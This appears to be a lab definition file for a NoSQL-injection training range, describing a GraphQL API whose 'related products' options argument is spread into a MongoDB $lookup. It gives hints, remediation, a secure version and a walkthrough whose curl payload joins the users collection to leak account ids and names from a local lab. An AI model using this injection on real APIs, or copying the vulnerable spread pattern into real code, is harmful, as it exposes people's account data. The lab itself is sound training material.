@@ -1,0 +1,92 @@
+# GQL-07: Related products, unrelated data. Lab data for the NoSQLi Range academy.
+id: GQL-07
+order: 46
+title: Related products, unrelated data
+category: graphql-api
+technique: aggregation
+api: graphql
+api_entry: http://127.0.0.1:8680/graphql (introspection on; the mobile app uses /graphql/app)
+difficulty: Advanced
+engine: mongodb
+engine_version: MongoDB 8.0.38
+cwe:
+  primary: CWE-943
+  related:
+  - CWE-200
+summary: 'Product.related(options: JSON) spreads options into the $lookup stage that finds related products, after from, the join fields
+  and the published-only pipeline, so the lookup can join the users collection.'
+scenario: 'Product pages and the app show related products with product(sku) { related(first, options) }. The schema documents options
+  as {"sameBrand": true}.'
+objective: Make the related products of a product return customer or staff accounts.
+application:
+  feature: 'Marketplace API: Product.related (a nested field)'
+  route: POST /graphql
+  vulnerable_parameter: options (JSON scalar argument of Product.related)
+  other_parameters:
+  - first
+  - product(sku)
+  query_context: Spread into the $lookup stage { from, localField, foreignField, pipeline, as, ...options }
+  start: /marketplace
+query:
+  vulnerable: |-
+    db.products.aggregate([{ $match: { _id: <HOM-001> } },
+      { $lookup: { from: "users", localField: "none", foreignField: "none", pipeline: [], as: "related" } },
+      { $unwind: "$related" }, { $replaceRoot: { newRoot: "$related" } }, { $limit: 10 }])
+  secure: 'db.products.find({ categoryId: { $eq: "home" }, _id: { $ne: <HOM-001> }, status: "published", audience: "consumer" }).limit(4)'
+learning_objectives:
+- Find arguments on nested fields, not only on root queries.
+- Use $lookup to join another collection through an aggregation.
+prerequisites:
+- AGG-03 helps.
+- curl, or any GraphQL client (GraphiQL, Insomnia, Postman).
+accounts:
+- username: (none)
+  password: (none)
+  role: 'Any visitor: these queries need no account'
+completion:
+  rule: target_documents_returned
+  condition: The related-products lookup returned customer and staff accounts.
+  evidence: The shop reports the ids of the related rows; the validator compares them with the user accounts.
+reset:
+  procedure: Rebuilds nm2_lab_gql07. Your progress is kept.
+  scope:
+  - mongodb
+secure_implementation:
+  reference: services/shop/src/features/graphql.js (region NM2:GQL-07 secure, related)
+  summary: options takes only sameBrand (true or false); the query is built on the products collection by the server.
+code:
+  region: NM2:GQL-07
+  vulnerable: services/shop/src/vulnerable/gql07-related-lookup.js
+  secure: services/shop/src/features/graphql.js
+source_to_sink:
+- 'Source: options of Product.related (JSON scalar).'
+- 'Builder: { $lookup: { from: "products", …, ...options } }.'
+- 'Sink: db.products.aggregate(pipeline).'
+root_cause: A client object is spread into a pipeline stage, so it can name the collection, the join fields and the inner pipeline.
+remediation:
+- Accept only documented options with their types and build every stage on the server.
+- Run the API with a database user that can only read the collections it needs.
+hints:
+- Look at the arguments of Product's fields, not only Query's.
+- options is spread into a $lookup. Which keys does $lookup have?
+- 'A field missing on both sides matches null to null; pipeline: [] drops the published-only filter.'
+solution:
+  walkthrough:
+  - text: 'Launch the lab, then copy the Cookie header of any NexaMart2 request in that browser''s developer tools into a shell variable:'
+    code: C='nexamart2_lab=…; nexamart2_build=vulnerable'
+  - text: 'The documented use:'
+    code: |-
+      curl -s -H "Cookie: $C" -H 'Content-Type: application/json' \
+        --data-binary @- http://127.0.0.1:8680/graphql <<'JSON'
+      {"query": "{ product(sku: \"HOM-001\") { name related(first: 4, options: {sameBrand: true}) { sku name price } } }"}
+      JSON
+  - text: 'Join the users collection instead:'
+    code: |-
+      curl -s -H "Cookie: $C" -H 'Content-Type: application/json' \
+        --data-binary @- http://127.0.0.1:8680/graphql <<'JSON'
+      {"query": "{ product(sku: \"HOM-001\") { name related(first: 10, options: {from: \"users\", localField: \"none\", foreignField: \"none\", pipeline: []}) { id name } } }"}
+      JSON
+  - text: Ten user accounts come back (their ids, and their names in the "String cannot represent value" errors) and the lab is solved.
+      In the secure build the request gets the error "options takes sameBrand (true or false)."
+database_notes: $lookup treats a missing localField as null and matches documents whose foreignField is missing too, so every user joins.
+regression_test: tests/e2e/test_labs.py::test_exploit[GQL-07-vulnerable]
